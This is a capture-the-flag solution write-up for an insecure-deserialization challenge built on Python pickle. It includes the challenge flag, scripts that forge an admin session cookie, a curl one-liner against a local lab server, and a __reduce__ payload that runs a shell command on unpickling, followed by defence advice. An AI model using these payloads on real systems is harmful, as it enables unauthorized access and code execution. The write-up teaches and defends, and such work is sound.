@@ -1,0 +1,239 @@
+=== WEASEL SESSION FORGE - SOLUTION WRITEUP ===
+
+CHALLENGE: Insecure Deserialization (Python Pickle)
+DIFFICULTY: Medium-Hard
+FLAG: 42BCN{pickle_deserialization_grants_power}
+
+=== VULNERABILITY OVERVIEW ===
+
+The application uses Python's pickle module to serialize UserSession objects and stores them in base64-encoded cookies. Pickle is inherently unsafe when deserializing untrusted data because it can execute arbitrary Python code.
+
+The vulnerability allows attackers to:
+1. Decode and inspect the session structure
+2. Create a malicious session object with elevated privileges
+3. Serialize and encode it back to replace the cookie
+4. Gain unauthorized access to admin functionality
+
+
+=== SOLUTION STEPS ===
+
+STEP 1: Initial Reconnaissance
+------------------------------
+1. Visit http://localhost:3405
+2. Log in with credentials: guest / guest123
+3. Observe that you're logged in as a "user" role
+4. Try accessing /admin - you get "Access denied - Admin only"
+
+STEP 2: Understanding Session Structure
+---------------------------------------
+1. Visit the /debug endpoint
+2. Observe the session cookie structure:
+   - Cookie is base64-encoded
+   - Contains username, role, and authenticated attributes
+   - Role is currently "user"
+
+STEP 3: Decode and Inspect the Cookie
+-------------------------------------
+Open browser DevTools and copy your session cookie, then in Python:
+
+```python
+import base64
+import pickle
+
+# Get your session cookie from browser DevTools
+session_cookie = "YOUR_SESSION_COOKIE_HERE"
+
+# Decode and deserialize
+decoded = base64.b64decode(session_cookie)
+user_session = pickle.loads(decoded)
+
+print(f"Username: {user_session.username}")
+print(f"Role: {user_session.role}")
+print(f"Authenticated: {user_session.authenticated}")
+```
+
+STEP 4: Forge an Admin Session
+------------------------------
+Create a Python script to forge an admin session:
+
+```python
+import pickle
+import base64
+
+class UserSession:
+    def __init__(self, username, role="user"):
+        self.username = username
+        self.role = role
+        self.authenticated = True
+
+# Create admin session
+admin_session = UserSession(username="hacker", role="admin")
+
+# Serialize and encode
+pickled = pickle.dumps(admin_session)
+encoded = base64.b64encode(pickled).decode('utf-8')
+
+print("Forged admin cookie:")
+print(encoded)
+```
+
+STEP 5: Replace Cookie and Access Admin Panel
+---------------------------------------------
+1. Copy the forged cookie from your Python script
+2. Open browser DevTools → Application/Storage → Cookies
+3. Replace the "session" cookie value with your forged cookie
+4. Refresh the page or visit /admin
+5. You now have admin access and can see the flag!
+
+
+=== ALTERNATIVE EXPLOIT: One-Liner ===
+
+Using curl with a forged cookie:
+
+```bash
+# Generate forged cookie
+python3 -c "import pickle,base64; \
+class U: \
+    def __init__(self): \
+        self.username='h4x0r'; \
+        self.role='admin'; \
+        self.authenticated=True; \
+print(base64.b64encode(pickle.dumps(U())).decode())"
+
+# Use the output as cookie
+curl -H "Cookie: session=FORGED_COOKIE_HERE" http://localhost:3405/admin
+```
+
+
+=== TECHNICAL EXPLANATION ===
+
+Why This Works:
+---------------
+1. **Client-Side Storage:** Session data stored in cookies is controlled by the client
+2. **No Integrity Check:** No HMAC or signature validates the cookie wasn't modified
+3. **Pickle Deserialization:** pickle.loads() trusts the data and reconstructs the object
+4. **Missing Authorization:** Server trusts the deserialized session data without verification
+
+The Pickle Problem:
+------------------
+Python's pickle module can execute arbitrary code during deserialization through:
+- __reduce__ method: Returns a callable and arguments to execute
+- __setstate__ method: Called when restoring object state
+- Module imports: Can import and execute any Python code
+
+Example of RCE (Remote Code Execution) via pickle:
+
+```python
+import pickle
+import os
+
+class Exploit:
+    def __reduce__(self):
+        # This will execute 'whoami' when unpickled
+        return (os.system, ('whoami',))
+
+malicious = pickle.dumps(Exploit())
+pickle.loads(malicious)  # Executes the command!
+```
+
+
+=== REAL-WORLD IMPACT ===
+
+Famous Incidents:
+-----------------
+1. **Equifax Breach (2017):** Apache Struts deserialization vulnerability led to 147M records stolen
+2. **Java Deserialization Attacks:** Affected WebLogic, JBoss, Jenkins, etc.
+3. **Ruby on Rails (CVE-2013-0156):** YAML/XML deserialization allowed RCE
+
+OWASP Classification:
+--------------------
+- **A08:2021 – Software and Data Integrity Failures**
+- Severity: Critical (can lead to RCE)
+- Common in: Session management, caching, API serialization
+
+
+=== DEFENSE STRATEGIES ===
+
+1. **Never Use Pickle for Untrusted Data**
+   - Use JSON for data serialization (can't execute code)
+   - Only pickle data from trusted sources
+
+2. **Use Signed Sessions**
+   ```python
+   from flask import session
+   app.secret_key = 'random-secret-key'
+   # Flask sessions are signed with HMAC
+   ```
+
+3. **Server-Side Sessions**
+   - Store session data on server (Redis, database)
+   - Only send session ID to client
+   
+4. **Integrity Protection**
+   - Sign serialized data with HMAC
+   - Verify signature before deserialization
+
+5. **Input Validation**
+   - Validate deserialized data structure
+   - Check object types and attributes
+   - Implement allowlists for classes
+
+Secure Alternative (Flask):
+---------------------------
+```python
+from flask import Flask, session
+app = Flask(__name__)
+app.secret_key = 'secure-random-secret-key'
+
+@app.route('/login', methods=['POST'])
+def login():
+    # Server-side signed session
+    session['username'] = 'guest'
+    session['role'] = 'user'
+    return redirect('/')
+
+@app.route('/admin')
+def admin():
+    if session.get('role') != 'admin':
+        return "Access denied", 403
+    return "Admin panel"
+```
+
+
+=== KEY TAKEAWAYS ===
+
+For CTF Players:
+----------------
+✓ Always inspect cookies and session data
+✓ Look for base64-encoded data (often serialized objects)
+✓ Research deserialization vulnerabilities for the tech stack
+✓ Test if you can modify session attributes (role, permissions, etc.)
+✓ Python pickle, Java serialization, PHP unserialize are common targets
+
+For Developers:
+---------------
+✓ NEVER deserialize untrusted data with pickle
+✓ Use JSON for client-side data serialization
+✓ Implement server-side session storage
+✓ Always sign/encrypt session cookies
+✓ Use framework-provided session management (Flask sessions, JWT, etc.)
+✓ Perform authorization checks server-side, not based on client data
+
+For Security Analysts:
+---------------------
+✓ Look for pickle.loads(), unserialize(), readObject() in code reviews
+✓ Check if session data is signed/encrypted
+✓ Verify authorization logic doesn't trust client-controlled data
+✓ Test session manipulation in penetration tests
+
+
+=== REFERENCES ===
+
+- OWASP Top 10 2021: A08:2021 – Software and Data Integrity Failures
+- CWE-502: Deserialization of Untrusted Data
+- Python Pickle Security: https://docs.python.org/3/library/pickle.html (Warning section)
+- PortSwigger: Insecure Deserialization
+- OWASP Deserialization Cheat Sheet
+
+---
+Challenge completed! You've learned how insecure deserialization can lead to privilege escalation and even remote code execution.
